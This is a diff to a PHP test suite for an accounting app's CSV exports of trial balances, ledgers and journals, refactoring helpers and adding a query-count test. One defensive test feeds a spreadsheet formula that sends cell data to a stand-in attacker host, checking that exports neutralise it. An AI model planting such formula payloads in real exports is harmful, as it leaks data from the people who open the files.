@@ -1,61 +1,10 @@
 <?php
 
 use App\Models\Account;
-use App\Models\FundCluster;
-use App\Models\JournalEntryVoucher;
 use App\Models\User;
 use App\Support\Csv;
+use Illuminate\Support\Facades\DB;
 use Symfony\Component\HttpFoundation\Response;
-
-function csv_fundCluster(string $code = '01', string $name = 'Regular Agency Fund'): FundCluster
-{
-    return FundCluster::create(['code' => $code, 'name' => $name, 'is_active' => true]);
-}
-
-function csv_account(string $code, array $overrides = []): Account
-{
-    return Account::create(array_merge([
-        'code' => $code,
-        'title' => "Account {$code}",
-        'account_group' => 'asset',
-        'normal_balance' => 'debit',
-        'is_contra' => false,
-        'is_postable' => true,
-        'is_active' => true,
-    ], $overrides));
-}
-
-/**
- * @param  list<array{account_id: int, debit?: string, credit?: string}>  $lines
- */
-function csv_jev(FundCluster $fundCluster, User $user, array $lines, string $date, ?string $particulars = null): JournalEntryVoucher
-{
-    static $counter = 0;
-    $counter++;
-
-    $jev = JournalEntryVoucher::create([
-        'jev_no' => sprintf('%s-2026-07-7%03d', $fundCluster->code, $counter),
-        'fund_cluster_id' => $fundCluster->id,
-        'date' => $date,
-        'particulars' => $particulars ?? 'CSV export test entry',
-        'journal_type' => 'GJ',
-        'status' => 'posted',
-        'prepared_by' => $user->id,
-        'posted_by' => $user->id,
-        'posted_at' => now(),
-    ]);
-
-    foreach (array_values($lines) as $index => $line) {
-        $jev->lines()->create([
-            'account_id' => $line['account_id'],
-            'debit' => $line['debit'] ?? '0.00',
-            'credit' => $line['credit'] ?? '0.00',
-            'line_no' => $index + 1,
-        ]);
-    }
-
-    return $jev;
-}
 
 /**
  * Drain a streamed response. Returns the body exactly as sent, byte order
@@ -107,9 +56,9 @@ function csv_records(Response $response): array
 
 beforeEach(function () {
     $this->user = User::factory()->create();
-    $this->fundCluster = csv_fundCluster();
-    $this->cash = csv_account('10101010');
-    $this->income = csv_account('40202010', ['account_group' => 'income', 'normal_balance' => 'credit']);
+    $this->fundCluster = report_fundCluster();
+    $this->cash = report_account('10101010');
+    $this->income = report_account('40202010', ['account_group' => 'income', 'normal_balance' => 'credit']);
 });
 
 it('redirects guests away from the csv exports', function () {
@@ -119,7 +68,7 @@ it('redirects guests away from the csv exports', function () {
 });
 
 it('exports the trial balance as csv with a labelled totals row', function () {
-    csv_jev($this->fundCluster, $this->user, [
+    report_jev($this->fundCluster, $this->user, [
         ['account_id' => $this->cash->id, 'debit' => '1500.00'],
         ['account_id' => $this->income->id, 'credit' => '1500.00'],
     ], '2026-07-10');
@@ -139,7 +88,7 @@ it('exports the trial balance as csv with a labelled totals row', function () {
 });
 
 it('labels totals so summing the amount column does not double count', function () {
-    csv_jev($this->fundCluster, $this->user, [
+    report_jev($this->fundCluster, $this->user, [
         ['account_id' => $this->cash->id, 'debit' => '1500.00'],
         ['account_id' => $this->income->id, 'credit' => '1500.00'],
     ], '2026-07-10');
@@ -157,7 +106,7 @@ it('labels totals so summing the amount column does not double count', function 
 });
 
 it('exports the general ledger as csv with labelled balance rows', function () {
-    csv_jev($this->fundCluster, $this->user, [
+    report_jev($this->fundCluster, $this->user, [
         ['account_id' => $this->cash->id, 'debit' => '900.00'],
         ['account_id' => $this->income->id, 'credit' => '900.00'],
     ], '2026-07-15');
@@ -189,7 +138,7 @@ it('refuses to export a general ledger without an account', function () {
 });
 
 it('exports a journal as csv with one record per line', function () {
-    csv_jev($this->fundCluster, $this->user, [
+    report_jev($this->fundCluster, $this->user, [
         ['account_id' => $this->cash->id, 'debit' => '250.00'],
         ['account_id' => $this->income->id, 'credit' => '250.00'],
     ], '2026-07-20');
@@ -207,10 +156,10 @@ it('exports a journal as csv with one record per line', function () {
 });
 
 it('keeps a particulars field containing a comma in one column', function () {
-    csv_jev($this->fundCluster, $this->user, [
+    report_jev($this->fundCluster, $this->user, [
         ['account_id' => $this->cash->id, 'debit' => '10.00'],
         ['account_id' => $this->income->id, 'credit' => '10.00'],
-    ], '2026-07-21', 'Supplies, equipment, and freight');
+    ], '2026-07-21', 'GJ', 'posted', 'Supplies, equipment, and freight');
 
     $records = csv_records($this->actingAs($this->user)->get(
         "/reports/journals/csv?journal_type=GJ&fund_cluster_id={$this->fundCluster->id}&year=2026&month=7"
@@ -220,10 +169,10 @@ it('keeps a particulars field containing a comma in one column', function () {
 });
 
 it('neutralises spreadsheet formulas in free-text fields', function () {
-    csv_jev($this->fundCluster, $this->user, [
+    report_jev($this->fundCluster, $this->user, [
         ['account_id' => $this->cash->id, 'debit' => '10.00'],
         ['account_id' => $this->income->id, 'credit' => '10.00'],
-    ], '2026-07-22', '=HYPERLINK("https://attacker.example/?d="&A1,"Total")');
+    ], '2026-07-22', 'GJ', 'posted', '=HYPERLINK("https://attacker.example/?d="&A1,"Total")');
 
     $records = csv_records($this->actingAs($this->user)->get(
         "/reports/journals/csv?journal_type=GJ&fund_cluster_id={$this->fundCluster->id}&year=2026&month=7"
@@ -247,7 +196,7 @@ it('leaves numeric amounts alone when neutralising formulas', function () {
 });
 
 it('writes a utf-8 byte order mark so excel reads non-ascii correctly', function () {
-    csv_jev($this->fundCluster, $this->user, [
+    report_jev($this->fundCluster, $this->user, [
         ['account_id' => $this->cash->id, 'debit' => '10.00'],
         ['account_id' => $this->income->id, 'credit' => '10.00'],
     ], '2026-07-23');
@@ -267,4 +216,27 @@ it('names the download after the report and period', function () {
     // The filename is the only place the export records what it is.
     expect($response->headers->get('content-disposition'))
         ->toContain('trial-balance-01-2026-07.csv');
+});
+
+it('does not read the whole chart of accounts to export one ledger', function () {
+    // resolveFilters loads every account to populate the picker on the index
+    // page. print and csv need one account, so they use resolveContext — a
+    // full-table read per export would otherwise scale with the chart of
+    // accounts, which is over a thousand rows for a complete Philippine RCA.
+    foreach (range(1, 25) as $n) {
+        report_account(sprintf('9%07d', $n));
+    }
+
+    $unfiltered = [];
+    DB::listen(function ($query) use (&$unfiltered) {
+        if (str_contains($query->sql, 'from "accounts"') && ! str_contains($query->sql, 'where')) {
+            $unfiltered[] = $query->sql;
+        }
+    });
+
+    $this->actingAs($this->user)->get(
+        "/reports/general-ledger/csv?account_id={$this->cash->id}&fund_cluster_id={$this->fundCluster->id}&date_from=2026-07-01&date_to=2026-07-31"
+    )->assertOk();
+
+    expect($unfiltered)->toBe([]);
 });
